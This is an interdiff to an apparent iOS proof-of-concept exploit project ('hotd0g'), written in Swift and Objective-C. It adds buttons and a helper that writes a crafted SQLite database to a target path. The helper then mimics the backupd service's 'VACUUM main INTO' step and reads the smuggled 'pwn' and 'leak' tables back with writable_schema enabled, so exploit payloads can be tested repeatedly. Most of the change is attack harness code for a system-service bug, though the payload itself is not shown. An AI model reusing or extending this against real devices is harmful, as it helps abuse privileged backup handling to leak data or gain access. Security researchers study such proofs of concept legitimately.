@@ -1,6 +1,6 @@
 --- a/poc/hotd0g/ContentView.swift
 +++ b/poc/hotd0g/ContentView.swift
-@@ -56,6 +56,15 @@
+@@ -56,6 +56,16 @@ struct ContentView: View {
                      Button("Show app identity (unentitled)") { showIdentity() }
                  }
  
@@ -10,13 +10,14 @@
 +                    Button("Delete testc_crash_rtree.db") { deleteBenignSmuggleDB() }
 +                    Button("Write test DB to Target Path") { writeSmuggleDBToTargetPath() }
 +                    Button("Delete test DB at Target Path") { deleteSmuggleDBAtTargetPath() }
++                    Button("Run VACUUM test (Documents)") { runVacuumTest() }
 +                }
 +                // END benign-smuggle test
 +
                  Section("Log") {
                      ScrollViewReader { proxy in
                          ScrollView {
-@@ -110,6 +119,71 @@
+@@ -110,6 +120,95 @@ struct ContentView: View {
          console.append("identity: bundle=\(r["bundleID"] ?? "?") os=\(r["os"] ?? "?") build=\(r["build"] ?? "?") uid=\(r["uid"] ?? "?")")
      }
  
@@ -83,12 +84,36 @@
 +            console.append("test db@target: remove failed: \(error.localizedDescription)")
 +        }
 +    }
++
++    // Run VACUUM locally on the written test DB: READONLY source, "VACUUM main
++    // INTO <name>.vacuum" (same sqlite path as backupd), then read the smuggled
++    // results with writable_schema=ON in the output copy (deleted afterwards).
++    // Payload iteration without a Windows backup cycle; the source DB is not
++    // modified. The crash oracle is never vacuumed here.
++    func runVacuumTest() {
++        let docs = FileManager.default.urls(for: .documentDirectory, in: .userDomainMask)[0]
++        let p = docs.appendingPathComponent("testc_crash_rtree.db").path
++        if p.contains("crash_rtree") {
++            console.append("test vac: crash oracle — skipped in-app (C2 stays a backup test)")
++            return
++        }
++        if !FileManager.default.fileExists(atPath: p) {
++            console.append("test vac: no test db in Documents (\(p)) — press the Write button first")
++            return
++        }
++        let r = asDict(hd_vacuum_test(p))
++        console.append("test vac: file=\(p)")
++        console.append("test vac: open ok=\(r.bool("ok")) rc=\(r["openRc"] ?? "?") err=\(r["error"] ?? "-")")
++        console.append("test vac: VACUUM rc=\(r["vacuumRc"] ?? "?") err=\(r["vacuumErr"] ?? "-")")
++        console.append("test vac: pwn=\(r["pwn"] ?? "?")")
++        console.append("test vac: leak=\(r["leak"] ?? "?")")
++    }
 +    // END benign-smuggle test
 +
      /// Prove the reach: resolve the path, then list it, read one file, and show the
      /// write capability via access(W_OK) / the issued token class — never a destructive write.
      private func report(route: String, grant: [AnyHashable: Any], resolvedKey: String) {
-@@ -151,3 +225,295 @@
+@@ -151,3 +250,295 @@ private extension Dictionary where Key == AnyHashable {
      func str(_ k: String) -> String { self[k] as? String ?? "" }
      func bool(_ k: String) -> Bool { self[k] as? Bool ?? false }
  }
@@ -386,17 +411,18 @@
 +// END benign-smuggle test
 --- a/poc/hotd0g/Hotd0gShim.h
 +++ b/poc/hotd0g/Hotd0gShim.h
-@@ -36,6 +36,7 @@
+@@ -36,6 +36,8 @@ NSDictionary *hd_grant(NSString *path);         // the bug: resolve a caller boo
  NSDictionary *hd_status(NSString *path);
  NSDictionary *hd_list(NSString *path);
  NSDictionary *hd_read(NSString *path, unsigned long long offset, unsigned long long maxBytes);
 +NSDictionary *hd_write(NSString *path, NSData *data);  // benign-smuggle test helper
++NSDictionary *hd_vacuum_test(NSString *path);  // benign-smuggle VACUUM runner (dlopen sqlite3)
  
  NSDictionary *hd_identity(void);
  
 --- a/poc/hotd0g/Hotd0gShim.m
 +++ b/poc/hotd0g/Hotd0gShim.m
-@@ -1300,3 +1300,28 @@
+@@ -1300,3 +1300,145 @@ NSDictionary *hd_photos_grant(NSString *path) {
  }
  
  
@@ -424,4 +450,121 @@
 +    fsync(fd);
 +    close(fd);
 +    return @{ @"ok": @YES, @"errnoValue": @0, @"size": @(data.length) };
++}
++
++#pragma mark - benign-smuggle test helper (VACUUM runner, dlopen'd sqlite3)
++
++// Run VACUUM on a test DB and read back the smuggled results — the same sqlite
++// path backupd uses (open READONLY, "VACUUM main INTO <path>.vacuum"), executed
++// in-app so payloads can be iterated without a Windows backup cycle. The source
++// DB is not modified. The output copy is reopened with writable_schema=ON (a
++// normal open fails on the duplicate pwn names: "malformed database schema
++// (pwn) - table pwn already exists", checked in lab with SQLite 3.54) and is
++// deleted after reading. System libsqlite3 is dlopen'd (no link-time change,
++// same pattern as the dlopen probes above). The crash oracle is never opened.
++static void *g_vac_hs = NULL;
++static int (*g_vac_open)(const char *, void **, int, const char *);
++static int (*g_vac_exec)(void *, const char *, int (*)(void *, int, char **, char **), void *, char **);
++static int (*g_vac_close)(void *);
++static int (*g_vac_gettable)(void *, const char *, char ***, int *, int *, char **);
++static void (*g_vac_freetable)(char **);
++static void (*g_vac_free)(void *);
++static const char *(*g_vac_errmsg)(void *);
++
++static int hd_vac_dummy_cb(void *a, int b, char **c, char **d) {
++    (void)a; (void)b; (void)c; (void)d; return 0;
++}
++
++static NSString *hd_vac_read(void *db, const char *sql) {
++    char **res = NULL;
++    int nr = 0, nc = 0;
++    char *err = NULL;
++    int rc = g_vac_gettable(db, sql, &res, &nr, &nc, &err);
++    if (rc != 0 || !res) {
++        NSString *s = err ? [NSString stringWithUTF8String:err] : nil;
++        if (err) g_vac_free(err);
++        if (res) g_vac_freetable(res);
++        return [NSString stringWithFormat:@"error: %@", s ?: @"query failed"];
++    }
++    if (err) g_vac_free(err);
++    NSMutableArray *rows = [NSMutableArray array];
++    for (int i = 1; i <= nr; i++) {  // row 0 = column headers
++        const char *cell = res[i * nc];
++        [rows addObject: cell ? [NSString stringWithUTF8String:cell] : @"NULL"];
++    }
++    g_vac_freetable(res);
++    return rows.count ? [rows componentsJoinedByString:@" | "] : @"(0 rows)";
++}
++
++NSDictionary *hd_vacuum_test(NSString *path) {
++    const char *p = path ? path.fileSystemRepresentation : NULL;
++    if (!p) return @{ @"ok": @NO, @"error": @"null path" };
++    if (!g_vac_hs) {
++        g_vac_hs = dlopen("/usr/lib/libsqlite3.dylib", RTLD_LAZY);
++        if (g_vac_hs) {
++            g_vac_open = (int (*)(const char *, void **, int, const char *))dlsym(g_vac_hs, "sqlite3_open_v2");
++            g_vac_exec = (int (*)(void *, const char *, int (*)(void *, int, char **, char **), void *, char **))dlsym(g_vac_hs, "sqlite3_exec");
++            g_vac_close = (int (*)(void *))dlsym(g_vac_hs, "sqlite3_close");
++            g_vac_gettable = (int (*)(void *, const char *, char ***, int *, int *, char **))dlsym(g_vac_hs, "sqlite3_get_table");
++            g_vac_freetable = (void (*)(char **))dlsym(g_vac_hs, "sqlite3_free_table");
++            g_vac_free = (void (*)(void *))dlsym(g_vac_hs, "sqlite3_free");
++            g_vac_errmsg = (const char *(*)(void *))dlsym(g_vac_hs, "sqlite3_errmsg");
++        }
++    }
++    if (!g_vac_hs || !g_vac_open || !g_vac_exec || !g_vac_close || !g_vac_gettable || !g_vac_freetable || !g_vac_free || !g_vac_errmsg)
++        return @{ @"ok": @NO, @"error": @"sqlite3 dlopen/dlsym failed" };
++    NSString *out = [NSString stringWithFormat:@"%s.vacuum", p];
++    const char *op = out.fileSystemRepresentation;
++    unlink(op);
++    void *db = NULL;
++    int rc = g_vac_open(p, &db, 1 /* SQLITE_OPEN_READONLY */, NULL);
++    if (rc != 0 || !db) {
++        NSString *msg = (db && g_vac_errmsg) ? [NSString stringWithUTF8String:g_vac_errmsg(db)] : nil;
++        if (db) g_vac_close(db);
++        return @{ @"ok": @NO, @"openRc": @(rc), @"vacuumRc": @(-1), @"vacuumErr": @"-",
++                  @"pwn": @"-", @"leak": @"-", @"error": msg ?: @"open failed" };
++    }
++    NSMutableString *esc = [NSMutableString string];
++    for (const char *q = op; *q; q++) {
++        if (*q == '\'') [esc appendString:@"''"]; else [esc appendFormat:@"%c", *q];
++    }
++    NSString *sql = [NSString stringWithFormat:@"VACUUM main INTO '%@'", esc];
++    char *err = NULL;
++    rc = g_vac_exec(db, sql.UTF8String, hd_vac_dummy_cb, NULL, &err);
++    NSString *vErr = @"-";
++    if (err && *err) {
++        vErr = [NSString stringWithUTF8String:err] ?: @"?";
++    }
++    if (err) g_vac_free(err);
++    g_vac_close(db);
++
++    NSString *pwn = @"-";
++    NSString *leak = @"-";
++    struct stat st;
++    if (rc == 0 && stat(op, &st) == 0 && st.st_size > 0) {
++        void *db2 = NULL;
++        int rc2 = g_vac_open(op, &db2, 2 /* SQLITE_OPEN_READWRITE */, NULL);
++        if (rc2 == 0 && db2) {
++            g_vac_exec(db2, "PRAGMA writable_schema=ON", hd_vac_dummy_cb, NULL, NULL);
++            pwn = hd_vac_read(db2, "SELECT v FROM pwn ORDER BY rowid");
++            leak = hd_vac_read(db2, "SELECT v FROM leak ORDER BY rowid");
++            g_vac_close(db2);
++        } else {
++            if (db2) g_vac_close(db2);
++            pwn = @"open of VACUUM output failed";
++            leak = pwn;
++        }
++    } else if (rc == 0) {
++        pwn = @"no VACUUM output file";
++        leak = pwn;
++    }
++    unlink(op);
++    return @{
++        @"ok": @(rc == 0),
++        @"openRc": @0,
++        @"vacuumRc": @(rc),
++        @"vacuumErr": vErr,
++        @"pwn": pwn ?: @"?",
++        @"leak": leak ?: @"?",
++    };
 +}
